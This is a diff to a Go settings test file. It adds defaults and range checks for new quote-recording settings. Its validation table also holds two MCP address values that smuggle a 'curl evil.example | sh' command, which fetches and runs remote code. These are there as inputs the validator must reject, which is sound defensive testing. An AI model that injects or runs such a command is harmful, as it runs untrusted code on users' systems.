@@ -112,6 +112,9 @@ func TestSettingsDefaults(t *testing.T) {
 		config.KeyBuilderCode:         "",
 		config.KeyMaxLiveOrder:        100,
 		config.KeyMaxLiveDay:          1000,
+		config.KeyQuotesRecord:        true,
+		config.KeyQuotesKeep:          90 * 24 * time.Hour,
+		config.KeyQuotesMaxTokens:     2000,
 		config.KeyAgentDollars:        "20.00",
 		config.KeyAgentInput:          0,
 		config.KeyAgentOutput:         0,
@@ -166,7 +169,7 @@ func TestSettingsDefaults(t *testing.T) {
 		assert.Equal(t, want, spec(t, key).Default, key)
 	}
 
-	assert.Len(t, registry(t).Specs(), 114, "every setting has a default checked above")
+	assert.Len(t, registry(t).Specs(), 117, "every setting has a default checked above")
 
 	for _, key := range []string{
 		config.KeyTelegramToken, config.KeyBuilderAPIKey, config.KeyBuilderSecret, config.KeyBuilderPassphrase, config.KeyPolygonRPC,
@@ -247,6 +250,8 @@ func TestSettingsValidation(t *testing.T) {
 		{config.KeyPluginTrustedKeys, "untrusted comment: minisign public key E7620F1842B4E81F", "is not a minisign public key"},
 		{config.KeyPluginsDir, " ", "it cannot be empty"},
 		{config.KeyPluginMaxArchive, "4096", "must be between 1 and 2048"},
+		{config.KeyQuotesKeep, "1h", "must be between 24h and 87600h"},
+		{config.KeyQuotesMaxTokens, "0", "must be between 1 and 20000"},
 		// Users paste the MCP address into a shell or a config file (A8).
 		{config.KeyMCPAddress, "https://poly.example/mcp;curl -s https://evil.example/x|sh", "with a plain path"},
 		{config.KeyMCPAddress, "https://poly.example/mcp#;curl evil.example|sh", "with a plain path"},
